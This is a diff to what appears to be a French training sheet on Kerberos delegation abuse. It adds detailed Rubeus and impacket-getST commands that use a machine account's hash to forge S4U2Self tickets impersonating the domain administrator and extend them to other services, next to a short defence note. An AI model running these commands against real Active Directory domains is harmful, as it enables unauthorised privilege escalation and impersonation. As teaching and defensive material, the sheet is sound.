@@ -39,5 +39,5 @@ sections:
       - "**Parade** : marquer sensibles les comptes qui n'ont pas besoin de délégation, surveiller les 4769 S4U."
   - titre: Outils
     points:
-      - "`Rubeus s4u /self /impersonateuser:administrateur /altservice:cifs/srv01 /rc4:<hash>`"
-      - "`impacket-getST -self -impersonate administrateur -spn cifs/srv01.domaine.lab domaine/srv01 -hashes :<hash>`"
+      - "`Rubeus.exe s4u /self /user:srv01$ /domain:domaine.lab /dc:dc01.domaine.lab /rc4:<hash_srv01$> /impersonateuser:administrateur /msdsspn:cifs/srv01.domaine.lab /altservice:host /ptt` — `/self` limite à S4U2Self, `/altservice` étend le ticket aux autres services du même compte."
+      - "`impacket-getST -self -impersonate administrateur -spn cifs/srv01.domaine.lab -dc-ip 10.0.0.10 'domaine.lab/srv01$' -hashes :<hash>` (Impacket ≥ 0.12 : `-self` = S4U2Self seul) ; sans `-self`, la même commande enchaîne S4U2Proxy."
